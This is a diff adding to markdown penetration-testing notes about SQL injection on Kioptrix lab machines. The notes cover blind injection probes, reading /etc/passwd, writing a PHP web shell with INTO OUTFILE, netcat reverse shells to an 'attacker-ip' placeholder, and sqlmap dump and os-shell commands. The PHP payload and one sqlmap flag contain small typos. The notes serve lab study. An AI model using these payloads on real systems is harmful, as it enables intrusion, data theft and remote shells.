@@ -123,3 +123,53 @@ SQL-Injection (Example VMs: Kioptrix 1.1, 1.2, 1.3)
                     -   From here you just issue commands
                         -   `ifconfig`
                         -   `nc -nv attacker-ip port`
+
+-   Blind SQL Injection
+
+    -   Not all injectable web sites return errors (most don't)
+    -   So we throw some injection attacks at it and see if we get any results
+        -   Try a GOOD statement like
+            -   `and 1=1;#`
+        -   Try a BAD statement like
+            -   `and 1=2;#`
+        -   Look for ANY change in the site's appearance
+            -   Changes are an indication of successful injections
+        -   If this doesn't work then...
+            -   `sleep()`
+                -   `http://kioptrix-3.com/gallery/gallery.php?id=1-sleep(5)`
+            -   If the site "hangs" then the `-sleep()` injection worked
+                -   We can use that as "WORKED/FAILED" indicator
+                -   Any *good* statement will hang the site for 5 seconds
+                -   Any *bad* statement will not hang the site
+-   Read/Write/Code Execution
+
+    -   Read a local file with `load_file("/path/to/file")`
+        -   `union all select 1,load_file("/etc/passwd"),3,4,5,6`
+    -   Write a local file with `into OUTFILE '/path/to/file'`
+        ------------------------------------------------------
+
+        ```
+        union all select 1,"<?php echo shell_exec($_GET['command']);?",3,4,5,6
+        into OUTFILE '/tmp/backdoor.php' --
+
+        ```
+
+        -   You will want to write exploit code to the web site's directory so that you can browse to that exploit page and run the code
+    -   Execute Code
+        -   Browse to the exploit page and define the command parameter
+            -   http://kioptrix-3.com/backdoor.php?cmd=nc -nv attacker-ip port -e /bin/bash
+            -   http://kioptrix-3.com/backdoor.php?cmd=nc -nv attacker-ip port -e cmd.exe
+-   sqlmap
+
+    -   Automate all this using `sqlmap`
+        -   `sqlmap -u http://kioptrix-3.com --crawl=1`
+            -   Searches for SQL injection points
+            -   Injection points displayed in PAYLOAD area
+        -   `sqlmap -u http://kioptrix-3.com/gallery/gallery.php?id=1 --dbms=mysql --dump --threads=5`
+            -   (injection point) --dbms (force db type) --threads (max number of HTTP requests)
+                -   Dumps table entries
+        -   `sqlmap -u http://kioptrix-3.com/gallery/gallery.php?id=1 --dbmsmysql --os-shell`
+            -   --os-shell (attempts to obtain remote shell from target)
+                -   From here you just issue commands
+                    -   `ifconfig`
+                    -   `nc -nv attacker-ip port`
